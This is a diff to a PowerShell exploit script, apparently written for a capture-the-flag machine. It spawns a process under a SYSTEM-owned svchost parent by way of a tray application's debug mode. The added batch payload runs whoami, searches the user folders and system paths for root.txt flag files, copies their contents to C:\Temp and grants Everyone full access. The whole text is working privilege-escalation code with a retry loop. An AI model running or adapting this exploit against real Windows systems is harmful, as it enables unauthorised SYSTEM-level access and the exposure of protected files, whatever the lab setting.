@@ -53,6 +53,17 @@ public class PS {
 
 New-Item -ItemType Directory -Force -Path C:\Temp | Out-Null
 
+# payload the SYSTEM child will run (clean .bat avoids CreateProcess quote issues)
+$bat = @'
+@echo off
+echo STARTED > C:\Temp\marker.txt
+whoami > C:\Temp\who.txt 2>&1
+dir /s /b C:\Users\*root.txt C:\root.txt C:\Windows\System32\config\root.txt > C:\Temp\find.txt 2>nul
+for /f "delims=" %%F in (C:\Temp\find.txt) do type "%%F" >> C:\Temp\root.txt 2>nul
+icacls C:\Temp\who.txt /grant Everyone:F >nul 2>&1
+'@
+Set-Content -Path C:\Temp\x.bat -Value $bat -Encoding ASCII
+
 for ($try=1; $try -le 6; $try++) {
   Write-Host "[*] attempt $try : flipping debug switch"
   New-Item -ItemType File -Force -Path $log | Out-Null
@@ -64,10 +75,10 @@ for ($try=1; $try -le 6; $try++) {
   if (-not $svc -or -not $tray) { Write-Host "[-] svc/tray not ready yet"; continue }
 
   Write-Host "[*] svchost(SYSTEM) PID=$svc  tray(/debug) PID=$($tray.ProcessId)"
-  Remove-Item C:\Temp\who.txt,C:\Temp\root.txt,C:\Temp\find.txt -ErrorAction SilentlyContinue
-  $cmd = 'cmd.exe /c "whoami > C:\Temp\who.txt 2>&1 & dir /s /b C:\Users\root.txt C:\Users\*\root.txt C:\root.txt > C:\Temp\find.txt 2>nul & for /f ""delims="" %F in (C:\Temp\find.txt) do @type ""%F"" >> C:\Temp\root.txt 2>nul & icacls C:\Temp\root.txt >nul 2>&1 && icacls C:\Temp\root.txt /grant Everyone:F >nul 2>&1"'
+  Remove-Item C:\Temp\marker.txt,C:\Temp\who.txt,C:\Temp\root.txt,C:\Temp\find.txt -ErrorAction SilentlyContinue
+  $cmd = 'C:\Windows\System32\cmd.exe /c C:\Temp\x.bat'
   $pid2 = [PS]::Run([int]$tray.ProcessId, [int]$svc, $cmd)
-  if ($pid2 -ne 0) { Start-Sleep 7; if (Test-Path C:\Temp\who.txt) { break } }
+  if ($pid2 -ne 0) { Start-Sleep 7; if (Test-Path C:\Temp\marker.txt) { Write-Host "[+] child executed"; break } else { Write-Host "[-] child spawned but did not run the batch" } }
 }
 
 Write-Host "`n===== whoami ====="
